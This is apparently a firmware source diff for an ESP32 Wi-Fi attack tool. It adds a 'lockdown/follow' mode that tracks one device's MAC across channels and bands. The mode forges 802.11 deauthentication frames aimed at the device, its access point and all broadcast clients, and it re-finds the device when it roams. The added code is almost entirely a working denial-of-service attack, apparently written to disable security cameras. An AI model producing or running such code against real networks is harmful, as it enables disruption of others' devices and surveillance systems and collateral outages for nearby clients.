@@ -2874,6 +2874,9 @@ void WiFiScan::StartScan(uint8_t scan_mode, uint16_t color) {
   // workflow re-enables station_profile right after this returns for the three
   // station-capable attacks; the serial command never does, so it stays legacy.
   this->station_profile = false;
+  // Any new scan cancels an in-progress camera lockdown/follow session, so a
+  // stale callback can never inject against an old target.
+  this->camera_follow_active = false;
   // Choose the heap-allocation policy for the NEW mode before anything runs:
   // AP-list scans route bulk allocations to PSRAM; every other mode -- Evil
   // Portal's softAP/web-server setup above all -- must build on the stock
@@ -2989,6 +2992,24 @@ void WiFiScan::StartScan(uint8_t scan_mode, uint16_t color) {
     this->startWiFiAttacks(scan_mode, color, text_table4[8]);
   else if (scan_mode == WIFI_ATTACK_CAMERA_DEAUTH)   // ported from Marauder Eternal
     this->startWiFiAttacks(scan_mode, color, "Camera Deauther");
+  else if (scan_mode == WIFI_ATTACK_CAMERA_FOLLOW) {
+    // Single-device lockdown/follow. startWiFiAttacks sets AP mode (for TX),
+    // promiscuous(true) and AUTO band (5 GHz capable); we add a mgmt+data
+    // promiscuous filter and our target-MAC callback so the callback relocks
+    // and injects wherever the target is heard, across APs and bands.
+    this->startWiFiAttacks(scan_mode, color, "Cam Lockdown");
+    wifi_promiscuous_filter_t follow_filt{};
+    follow_filt.filter_mask =
+        WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA;
+    esp_wifi_set_promiscuous_filter(&follow_filt);
+    esp_wifi_set_promiscuous_rx_cb(&WiFiScan::cameraFollowSnifferCallback);
+    this->camera_follow_active = true;
+    this->camera_follow_seen = false;
+    this->camera_follow_hits = 0;
+    this->camera_follow_next_ui = 0;
+    this->camera_follow_hop_ms = millis();
+    this->camera_follow_sweep_idx = 0;
+  }
   else if (scan_mode == WIFI_ATTACK_DEAUTH_MANUAL)
     this->startWiFiAttacks(scan_mode, color, text_table4[8]);
   else if (scan_mode == WIFI_ATTACK_DEAUTH_TARGETED)
@@ -11393,6 +11414,15 @@ void WiFiScan::setCameraDeauthTargets(
     this->camera_deauth_targets.links[index].txSuccess = 0;
     this->camera_deauth_targets.links[index].txFailed = 0;
   }
+  // Lockdown/follow target: the single device MAC to chase. links[0].camera is
+  // the device's own address (addressBytes) from the picker. Harmless to copy
+  // for a non-follow plan; it is only used when WIFI_ATTACK_CAMERA_FOLLOW runs.
+  if (targets.count > 0)
+    memcpy(this->camera_follow_mac, targets.links[0].camera, 6);
+  this->camera_follow_seen = false;
+  this->camera_follow_hits = 0;
+  this->camera_follow_cur_channel = 0;
+  memset(this->camera_follow_bssid, 0, 6);
 }
 
 void WiFiScan::sendCameraDeauthFrame(WiFiCameraDetector::DeauthLink& link) {
@@ -11426,6 +11456,108 @@ void WiFiScan::sendCameraDeauthFrame(WiFiCameraDetector::DeauthLink& link) {
       }
     }
   }
+}
+
+// Single-device lockdown burst: deauth the target off its current AP from both
+// directions, then a short broadcast burst on that AP (reliable even when the
+// device ignores unicast, at the cost of briefly nudging the AP's other
+// clients -- the chosen lockdown trade-off). Builds a LOCAL frame so the
+// WiFi-task callback and the Arduino-task main loop never share one buffer.
+void WiFiScan::sendCameraFollowBurst(const uint8_t* mac, const uint8_t* bssid) {
+  uint8_t f[26] = { 0xc0, 0x00, 0x3a, 0x01,
+                    0, 0, 0, 0, 0, 0,   0, 0, 0, 0, 0, 0,   0, 0, 0, 0, 0, 0,
+                    0xf0, 0xff, 0x02, 0x00 };   // deauth, reason 2
+  // 1) device <- AP ("the AP dropped you"): addr1=device, addr2/3=AP
+  memcpy(f + 4, mac, 6); memcpy(f + 10, bssid, 6); memcpy(f + 16, bssid, 6);
+  for (uint8_t i = 0; i < 3; i++)
+    if (esp_wifi_80211_tx(WIFI_IF_AP, f, sizeof(f), false) == ESP_OK)
+      packets_sent++;
+  // 2) AP <- device ("the device left"): addr1=AP, addr2=device, addr3=AP
+  memcpy(f + 4, bssid, 6); memcpy(f + 10, mac, 6); memcpy(f + 16, bssid, 6);
+  for (uint8_t i = 0; i < 3; i++)
+    if (esp_wifi_80211_tx(WIFI_IF_AP, f, sizeof(f), false) == ESP_OK)
+      packets_sent++;
+  // 3) broadcast burst on this AP: addr1=FF.., addr2/3=AP
+  memset(f + 4, 0xFF, 6); memcpy(f + 10, bssid, 6); memcpy(f + 16, bssid, 6);
+  for (uint8_t i = 0; i < 3; i++)
+    if (esp_wifi_80211_tx(WIFI_IF_AP, f, sizeof(f), false) == ESP_OK)
+      packets_sent++;
+  this->camera_follow_hits++;
+}
+
+// Promiscuous callback for lockdown/follow. Whenever a frame involving the
+// target MAC is heard (on ANY channel/band/AP), record where it is and inject a
+// burst there immediately. The main loop then keeps hammering that AP and, once
+// the target goes quiet here (it roamed), sweeps to re-find it.
+void WiFiScan::cameraFollowSnifferCallback(void* buf,
+                                           wifi_promiscuous_pkt_type_t type) {
+  extern WiFiScan wifi_scan_obj;   // global instance (declared locally, as the
+                                   // other static sniffer callbacks do here)
+  if (!wifi_scan_obj.camera_follow_active) return;
+  if (type != WIFI_PKT_MGMT && type != WIFI_PKT_DATA) return;
+  const wifi_promiscuous_pkt_t* pkt = (const wifi_promiscuous_pkt_t*)buf;
+  if (pkt->rx_ctrl.sig_len < 24) return;
+  const uint8_t* p = pkt->payload;
+  const uint8_t* a1 = p + 4;
+  const uint8_t* a2 = p + 10;
+  const uint8_t* a3 = p + 16;
+  const uint8_t* mac = wifi_scan_obj.camera_follow_mac;
+  const bool isSrc = memcmp(a2, mac, 6) == 0;
+  const bool isDst = memcmp(a1, mac, 6) == 0;
+  if (!isSrc && !isDst) return;                 // frame does not involve target
+  // Which address is the AP/BSSID the target is talking through. addr3 for
+  // most frames; refine with toDS/fromDS for data frames.
+  const uint16_t fc = p[0] | ((uint16_t)p[1] << 8);
+  const uint8_t ftype = (fc >> 2) & 0x03;
+  const uint8_t* bssid = a3;
+  if (ftype == 2) {                             // data frame
+    const bool toDs = (fc & 0x0100) != 0;
+    const bool fromDs = (fc & 0x0200) != 0;
+    if (toDs && !fromDs) bssid = a1;
+    else if (!toDs && fromDs) bssid = a2;
+  }
+  if ((bssid[0] & 0x01) || memcmp(bssid, mac, 6) == 0)
+    return;                                     // no usable unicast AP address
+  memcpy(wifi_scan_obj.camera_follow_bssid, bssid, 6);
+  wifi_scan_obj.camera_follow_cur_channel = pkt->rx_ctrl.channel;
+  wifi_scan_obj.camera_follow_seen = true;
+  wifi_scan_obj.camera_follow_last_ms = millis();
+  wifi_scan_obj.sendCameraFollowBurst(mac, bssid);   // hit it now, on-channel
+}
+
+void WiFiScan::drawCameraFollowStatus() {
+  #ifdef HAS_SCREEN
+    char mac[18]{}; char ap[18]{};
+    snprintf(mac, sizeof(mac), "%02X:%02X:%02X:%02X:%02X:%02X",
+             camera_follow_mac[0], camera_follow_mac[1], camera_follow_mac[2],
+             camera_follow_mac[3], camera_follow_mac[4], camera_follow_mac[5]);
+    snprintf(ap, sizeof(ap), "%02X:%02X:%02X:%02X:%02X:%02X",
+             camera_follow_bssid[0], camera_follow_bssid[1], camera_follow_bssid[2],
+             camera_follow_bssid[3], camera_follow_bssid[4], camera_follow_bssid[5]);
+    const bool locked = camera_follow_seen &&
+                        (millis() - camera_follow_last_ms < 1500);
+    display_obj.tft.fillRect(0, 16, TFT_WIDTH, 16, locked ? TFT_RED : TFT_NAVY);
+    display_obj.tft.fillRect(0, 32, TFT_WIDTH, TFT_HEIGHT - 32, TFT_BLACK);
+    display_obj.tft.setTextDatum(TC_DATUM);
+    display_obj.tft.setTextSize(1);
+    display_obj.tft.setTextColor(TFT_WHITE, locked ? TFT_RED : TFT_NAVY);
+    display_obj.tft.drawString(locked ? "LOCKDOWN: ON TARGET"
+                                      : "LOCKDOWN: SEARCHING",
+                               TFT_WIDTH / 2, 20, 1);
+    display_obj.tft.setTextDatum(TL_DATUM);
+    display_obj.tft.setTextColor(TFT_WHITE, TFT_BLACK);
+    display_obj.tft.drawString(String("DEV ") + mac, 2, 36, 1);
+    display_obj.tft.drawString(String("AP  ") +
+        (camera_follow_seen ? ap : "(hunting...)"), 2, 50, 1);
+    display_obj.tft.drawString(String("CH ") + camera_follow_cur_channel +
+        "  bursts:" + camera_follow_hits, 2, 64, 1);
+    display_obj.tft.setTextColor(TFT_LIGHTGREY, TFT_BLACK);
+    #ifdef SINGLE_BUTTON_NAV
+      display_obj.tft.drawString("Hold BOOT: stop", 2, 82, 1);
+    #else
+      display_obj.tft.drawString("Center / C: stop", 2, 82, 1);
+    #endif
+  #endif
 }
 
 void WiFiScan::drawCameraDeauthStatus() {
@@ -13916,6 +14048,32 @@ void WiFiScan::main(uint32_t currentTime)
     if (static_cast<int32_t>(millis() - camera_deauth_next_ui) >= 0) {
       camera_deauth_next_ui = millis() + 250;
       this->drawCameraDeauthStatus();
+    }
+  }
+
+  else if (currentScanMode == WIFI_ATTACK_CAMERA_FOLLOW) {
+    const uint32_t now = millis();
+    const uint32_t FOLLOW_LOCK_MS = 1500;
+    const bool locked = this->camera_follow_seen &&
+                        (now - this->camera_follow_last_ms < FOLLOW_LOCK_MS);
+    if (locked) {
+      // Hammer the AP the target is currently on. The callback keeps relocking
+      // (and injecting) as long as the target is still heard here.
+      if (this->set_channel != this->camera_follow_cur_channel)
+        this->changeChannel(this->camera_follow_cur_channel);
+      this->sendCameraFollowBurst(this->camera_follow_mac,
+                                  this->camera_follow_bssid);
+    } else if (now - this->camera_follow_hop_ms >= 120) {
+      // Lost it (roamed) -> sweep the dual-band table; the callback relocks the
+      // instant the target is heard again on any channel / band / AP.
+      this->camera_follow_hop_ms = now;
+      this->camera_follow_sweep_idx =
+          (this->camera_follow_sweep_idx + 1) % DUAL_BAND_CHANNELS;
+      this->changeChannel(this->dual_band_channels[this->camera_follow_sweep_idx]);
+    }
+    if (static_cast<int32_t>(now - this->camera_follow_next_ui) >= 0) {
+      this->camera_follow_next_ui = now + 250;
+      this->drawCameraFollowStatus();
     }
   }
 
